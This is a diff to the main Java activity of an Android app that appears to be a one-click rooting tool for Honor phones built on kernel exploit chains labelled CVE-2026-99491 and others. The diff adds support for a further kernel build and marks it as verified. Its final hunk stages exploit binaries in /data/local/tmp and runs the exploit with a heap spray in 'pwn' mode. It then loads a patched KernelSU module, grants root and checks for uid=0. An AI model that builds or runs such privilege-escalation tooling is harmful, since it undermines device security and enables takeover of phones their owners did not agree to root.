@@ -80,6 +80,8 @@ public class MainActivity extends Activity {
     private static final String WORK = "/data/local/tmp/cve99491";
     private static final String REL =
             "6.12.58-android16-6-g142ddad31e60-abogki576095858-4k";
+    private static final String REL_125 =
+            "6.12.81-android16-6-g890797cbdad4-abogki586174351-4k";
     private static final int MIN_UPTIME_SEC = 300;
 
     private static int C_BG = Color.parseColor("#090B0D");
@@ -140,7 +142,7 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-g2646292297b1",
                     "上游实验适配", "实验适配", "0"},
             {"6.12.81-android16-6-g890797cbdad4-abogki586174351-4k",
-                    "HOneClick 公开适配", "实验适配", "0"},
+                    "Magic9 / AAP-125（实机验证）", "已验证", "1"},
             {"6.6.139-android15-8-g160d27909d27-abogki586174352-4k",
                     "HOneClick 公开适配", "实验适配", "0"}
     };
@@ -154,7 +156,7 @@ public class MainActivity extends Activity {
     // Public model/kernel mappings; these are experimental until a matching
     // payload is validated on the exact kernel build.
     private static final String[][] EXPERIMENTAL_MODELS = {
-            {"荣耀 Magic9", "MLY-AN00", "实验适配", "g142 / g3a7ac"},
+            {"荣耀 Magic9", "MLY-AN00", "g890797 已验证", "g142 / g3a7ac / g890797"},
             {"荣耀 Magic9 Pro Max", "WKL-AN20 / WKL-AN80", "实验适配", "g928 / gfee"},
             {"荣耀 Magic8 Pro Air", "LDY-AN00", "实验适配", "g4b36"},
             {"荣耀 Magic8 Pro", "BKQ-AN10", "实验适配", "g3a7ac"},
@@ -392,8 +394,9 @@ public class MainActivity extends Activity {
             }
         } else if (Shell.isUsb()) {
             setStatus("状态：USB 调试：复制电脑命令并在电脑终端运行", "#D8B36C");
-        } else if (REL.equals(kernel)) {
-            setStatus("状态：内核已匹配 g142，等待检查 Shizuku", "#D8B36C");
+        } else if (supportsKernel(CHAIN_99491, kernel)) {
+            setStatus("状态：内核已匹配 " + (REL_125.equals(kernel) ? "g890797（Magic9）" : "g142")
+                    + "，等待检查 Shizuku", "#D8B36C");
         } else {
             setStatus("状态：当前内核未匹配内置载荷", "#D88F8F");
         }
@@ -497,15 +500,24 @@ public class MainActivity extends Activity {
         String savedCode = sp.getString("target_model_code", null);
         String savedShort = sp.getString("target_kernel_short", null);
         String savedRelease = sp.getString("target_kernel_release", null);
+        String actual = currentKernel();
+        boolean actualKnown = false;
+        for (String[] r : MODEL_VERSIONS) {
+            if (r[1].equals(Build.MODEL)
+                    && actual.equals(kernelReleaseForShort(r[2]))) {
+                actualKnown = true;
+                break;
+            }
+        }
         if (savedName != null && savedCode != null && savedShort != null
-                && savedRelease != null && !savedRelease.isEmpty()) {
+                && savedRelease != null && !savedRelease.isEmpty()
+                && (savedRelease.equals(actual) || !actualKnown)) {
             targetModelName = savedName;
             targetModelCode = savedCode;
             targetKernelShort = savedShort;
             targetKernelRelease = savedRelease;
             return;
         }
-        String actual = currentKernel();
         for (String[] r : MODEL_VERSIONS) {
             if (!r[1].equals(Build.MODEL)) continue;
             String release = kernelReleaseForShort(r[2]);
@@ -1514,9 +1526,28 @@ public class MainActivity extends Activity {
         if (!"MLY-AN00".equals(Build.MODEL)) return;
         targetModelName = "荣耀 Magic9";
         targetModelCode = "MLY-AN00";
-        targetKernelShort = "g142";
-        targetKernelRelease = REL;
-        if (!CHAIN_99491.equals(selectedChain) && !CHAIN_98260.equals(selectedChain)
+        String actual = currentKernel();
+        String matchedShort = null;
+        String matchedRelease = null;
+        for (String[] r : MODEL_VERSIONS) {
+            if (!r[0].equals("荣耀 Magic9")) continue;
+            String release = kernelReleaseForShort(r[2]);
+            if (actual.equals(release)) {
+                matchedShort = r[2];
+                matchedRelease = release;
+                break;
+            }
+        }
+        if (matchedShort == null) {
+            matchedShort = "g890797";
+            matchedRelease = REL_125;
+        }
+        targetKernelShort = matchedShort;
+        targetKernelRelease = matchedRelease;
+        String preferred = preferredChainForKernel(targetKernelRelease);
+        if (preferred != null) {
+            selectedChain = preferred;
+        } else if (!CHAIN_99491.equals(selectedChain) && !CHAIN_98260.equals(selectedChain)
                 && !CHAIN_53361.equals(selectedChain)) {
             selectedChain = CHAIN_99491;
         }
@@ -1796,14 +1827,14 @@ public class MainActivity extends Activity {
         vulnValue = addPair(kcard, tr("当前漏洞链", "Selected chain"), "", C_TEXT);
         payloadValue = addPair(kcard, tr("载荷来源", "Payload source"), "", C_TEXT);
         modeValue = addPair(kcard, tr("利用模式", "Exploit mode"), "", C_TEXT);
-        addNote(kcard, tr("已验证 1 个 · 上游实验适配 " + (KERNELS.length - 1) + " 个",
-                "1 verified · " + (KERNELS.length - 1) + " upstream experimental"));
+        addNote(kcard, tr("已验证 2 个 · 上游实验适配 " + (KERNELS.length - 2) + " 个",
+                "2 verified · " + (KERNELS.length - 2) + " upstream experimental"));
         addNote(kcard, tr(
-                "主链 99491 仅 g142 内置完整载荷；备用链 53361 支持 g142，"
+                "主链 99491 内置 g142 与 g890797（Magic9 / AAP-125）完整载荷；备用链 53361 支持 g142，"
                         + "98260 支持 g142 / g3a7ac / gfde。机型/内核完整列表在“检查数据库”中。",
-                "Main chain 99491 includes a complete payload for g142 only. Fallback chain "
-                        + "53361 supports g142; 98260 supports g142 / g3a7ac / gfde. See "
-                        + "\"Check database\" for the full model/kernel list."));
+                "Main chain 99491 includes complete payloads for g142 and g890797 (Magic9 / AAP-125). "
+                        + "Fallback chain 53361 supports g142; 98260 supports g142 / g3a7ac / gfde. "
+                        + "See \"Check database\" for the full model/kernel list."));
 
         // ---- 清理 ----
         LinearLayout ccard = addCard(root);
@@ -2760,14 +2791,14 @@ public class MainActivity extends Activity {
         vulnValue = addPair(kcard, tr("当前漏洞链", "Selected chain"), "", C_TEXT);
         payloadValue = addPair(kcard, tr("载荷来源", "Payload source"), "", C_TEXT);
         modeValue = addPair(kcard, tr("利用模式", "Exploit mode"), "", C_TEXT);
-        addNote(kcard, tr("已验证 1 个 · 上游实验适配 " + (KERNELS.length - 1) + " 个",
-                "1 verified · " + (KERNELS.length - 1) + " upstream experimental"));
+        addNote(kcard, tr("已验证 2 个 · 上游实验适配 " + (KERNELS.length - 2) + " 个",
+                "2 verified · " + (KERNELS.length - 2) + " upstream experimental"));
         addNote(kcard, tr(
-                "主链 99491 仅 g142 内置完整载荷；备用链 53361 支持 g142，"
+                "主链 99491 内置 g142 与 g890797（Magic9 / AAP-125）完整载荷；备用链 53361 支持 g142，"
                         + "98260 支持 g142 / g3a7ac / gfde。机型/内核完整列表在“检查数据库”中。",
-                "Main chain 99491 includes a complete payload for g142 only. Fallback chain "
-                        + "53361 supports g142; 98260 supports g142 / g3a7ac / gfde. See "
-                        + "\"Check database\" for the full model/kernel list."));
+                "Main chain 99491 includes complete payloads for g142 and g890797 (Magic9 / AAP-125). "
+                        + "Fallback chain 53361 supports g142; 98260 supports g142 / g3a7ac / gfde. "
+                        + "See \"Check database\" for the full model/kernel list."));
 
         // ---- 清理 ----
         LinearLayout ccard = addCard(root);
@@ -2828,8 +2859,8 @@ public class MainActivity extends Activity {
         final String[] keys = {CHAIN_99491, CHAIN_98260, CHAIN_53361};
         final String[] titles = {"CVE-2026-99491", "CVE-2026-98260", "CVE-2026-53361"};
         final String[] subtitles = {
-                tr("主链 · 公开 2026-11-19 · g142 已验证",
-                        "Main · published 2026-11-19 · g142 verified"),
+                tr("主链 · 公开 2026-11-19 · g142 / g890797 已验证",
+                        "Main · published 2026-11-19 · g142 / g890797 verified"),
                 tr("实验备用 · 公开 2026-10-06 · g142/g3a7ac/gfde",
                         "Fallback · published 2026-10-06 · g142/g3a7ac/gfde"),
                 tr("实验备用 · 公开 2026-07-04 · 仅 g142",
@@ -2913,13 +2944,14 @@ public class MainActivity extends Activity {
                             + "Requires official KernelSU; not yet verified on AAP-AN00"));
         } else {
             chainSupport.setText(tr("支持机型（CVE-2026-99491）：\n"
-                            + "已验证：荣耀 WIN（AAP-AN00）、荣耀 MagicPad 3 Pro 13.3 英寸（YLP-W00）\n"
-                            + "实验适配：荣耀 Magic9、荣耀 Magic9 Pro Max、荣耀 Magic8 Pro Air、"
+                            + "已验证：荣耀 WIN（AAP-AN00）、荣耀 MagicPad 3 Pro 13.3 英寸（YLP-W00）、"
+                            + "荣耀 Magic9（MLY-AN00，g890797）\n"
+                            + "实验适配：荣耀 Magic9 Pro Max、荣耀 Magic8 Pro Air、"
                             + "荣耀 Magic8 Pro、荣耀 WIN RT、荣耀 WIN RT2、荣耀 GT、荣耀 X70",
                     "Supported models (CVE-2026-99491):\n"
                             + "Verified: Honor WIN (AAP-AN00), Honor MagicPad 3 Pro 13.3-inch "
-                            + "(YLP-W00)\n"
-                            + "Experimental: Honor Magic9, Honor Magic9 Pro Max, "
+                            + "(YLP-W00), Honor Magic9 (MLY-AN00, g890797)\n"
+                            + "Experimental: Honor Magic9 Pro Max, "
                             + "Honor Magic8 Pro Air, Honor Magic8 Pro, Honor WIN RT, "
                             + "Honor WIN RT2, Honor GT, Honor X70"));
         }
@@ -3031,7 +3063,7 @@ public class MainActivity extends Activity {
         if (chainSummary != null) {
             String cve = cveIdForChain(selectedChain);
             String kind = CHAIN_99491.equals(selectedChain)
-                    ? tr("主链 · g142 已验证", "Main · g142 verified")
+                    ? tr("主链 · g142 / g890797 已验证", "Main · g142 / g890797 verified")
                     : tr("实验备用链", "Experimental fallback");
             chainSummary.setText("当前：" + cve + " · " + kind + (matched ? "" : tr(" · 内核不匹配", " · kernel mismatch")));
         }
@@ -3076,13 +3108,17 @@ public class MainActivity extends Activity {
     }
 
     private static boolean supportsKernel(String chain, String kernel) {
+        if (CHAIN_53361.equals(chain)) return REL.equals(kernel);
+        if (CHAIN_99491.equals(chain)) {
+            return REL.equals(kernel) || REL_125.equals(kernel);
+        }
         if (CHAIN_98260.equals(chain)) {
             for (String k : KERNELS_98260) {
                 if (k.equals(kernel)) return true;
             }
             return false;
         }
-        return REL.equals(kernel);
+        return false;
     }
 
     private void selectChain(final String key) {
@@ -5620,6 +5656,84 @@ public class MainActivity extends Activity {
                         String su53361 = Shell.exec("su -c id 2>&1");
                         append("[*] su 检测: " + firstLine(su53361) + "\n");
                         ok = su53361.contains("uid=0");
+                        return;
+                    }
+
+                    // 3b) g890797 / AAP-125 (Magic9) uses HOneClick 2.1-beta's
+                    //     dedicated 99491 port and fixed /data/local/tmp names.
+                    if (REL_125.equals(targetKernelRelease)) {
+                        if (!KERNELSU_PKG.equals(chosen.pkg)) {
+                            append("[-] g890797 / AAP-125 适配目前仅支持 KernelSU 官方管理器\n");
+                            setStatus("状态：g890797 需要 KernelSU 官方管理器", "#D88F8F");
+                            handled = true;
+                            return;
+                        }
+                        append("[*] 使用 g890797 / AAP-125 适配载荷（Magic9）\n");
+                        String src125 = Assets.extract125(MainActivity.this);
+                        append("[*] 125 资源已解出\n");
+                        String mv125 = "mkdir -p " + WORK
+                                + " && rm -rf " + WORK + "/cache"
+                                + " && rm -f " + WORK + "/exp125 " + WORK + "/ko_patch "
+                                + WORK + "/ko_syms-125.txt " + WORK + "/ksu-template-125.ko "
+                                + WORK + "/ksud " + WORK + "/root_stage.sh "
+                                + WORK + "/ksu_grant " + WORK + "/ksu_grant.sh "
+                                + WORK + "/root_id " + WORK + "/ksu-patched-125.ko 2>/dev/null;"
+                                + " rm -f /data/local/tmp/exp125 /data/local/tmp/ko_patch "
+                                + "/data/local/tmp/ko_syms-125.txt /data/local/tmp/ksu-template-125.ko "
+                                + "/data/local/tmp/ksud /data/local/tmp/root_stage.sh "
+                                + "/data/local/tmp/ksu-patched-125.ko /data/local/tmp/root_id 2>/dev/null;"
+                                + " cp " + src125 + "/* " + WORK + "/"
+                                + " && cp " + WORK + "/ko_patch " + WORK + "/ko_syms-125.txt "
+                                + WORK + "/ksu-template-125.ko " + WORK + "/ksud "
+                                + WORK + "/root_stage.sh /data/local/tmp/"
+                                + " && chmod 755 " + WORK + "/exp125 " + WORK + "/ko_patch "
+                                + WORK + "/ksu_grant " + WORK + "/ksu_grant.sh "
+                                + WORK + "/ksud " + WORK + "/root_stage.sh "
+                                + "/data/local/tmp/ko_patch /data/local/tmp/ksud "
+                                + "/data/local/tmp/root_stage.sh"
+                                + " && chmod 644 " + WORK + "/ko_syms-125.txt "
+                                + WORK + "/ksu-template-125.ko "
+                                + "/data/local/tmp/ko_syms-125.txt "
+                                + "/data/local/tmp/ksu-template-125.ko";
+                        append("[*] 部署 125 工作目录\n");
+                        String mv125Out = Shell.exec(mv125);
+                        if (mv125Out.contains("__ERR__") || mv125Out.contains("Permission denied")) {
+                            append(mv125Out);
+                            setStatus("状态：125 资源部署失败，请重试", "#D88F8F");
+                            return;
+                        }
+                        String boot125 = firstLine(Shell.exec(
+                                "cat /proc/sys/kernel/random/boot_id 2>/dev/null"));
+                        if (!boot125.isEmpty()) {
+                            String mark = Shell.exec("mkdir -p " + WORK
+                                    + " && printf '%s\\n' '" + boot125 + "' > "
+                                    + WORK + "/exp.bootid 2>&1");
+                            if (mark.contains("Permission denied") || mark.contains("__ERR__")) {
+                                append(mark);
+                                setStatus("状态：写入本次开机标记失败", "#D88F8F");
+                                handled = true;
+                                return;
+                            }
+                        }
+                        append("[*] 执行 CVE-2026-99491（AAP-125 / Magic9）…\n");
+                        ui.post(new Runnable() {
+                            public void run() { showExecDialog(); }
+                        });
+                        String out125 = Shell.exec("cd " + WORK + " && HONOR_WORK=" + WORK
+                                + " ./exp125 --stage pwn --no-avc --spray 512 2>&1");
+                        append(out125);
+                        if (out125.contains("LOADKSU DONE module_live=1")) {
+                            String grant = Shell.exec("cd " + WORK + " && HONOR_WORK=" + WORK
+                                    + " ./ksu_grant 2>&1");
+                            append(grant);
+                            String rootId = Shell.exec("cat " + WORK + "/root_id 2>&1");
+                            append("[*] root_id: " + firstLine(rootId) + "\n");
+                        } else {
+                            append("[-] 125 提权未检测到 LOADKSU DONE\n");
+                        }
+                        String su = Shell.exec("su -c id 2>&1");
+                        append("[*] su 检测: " + firstLine(su) + "\n");
+                        ok = su.contains("uid=0");
                         return;
                     }
 
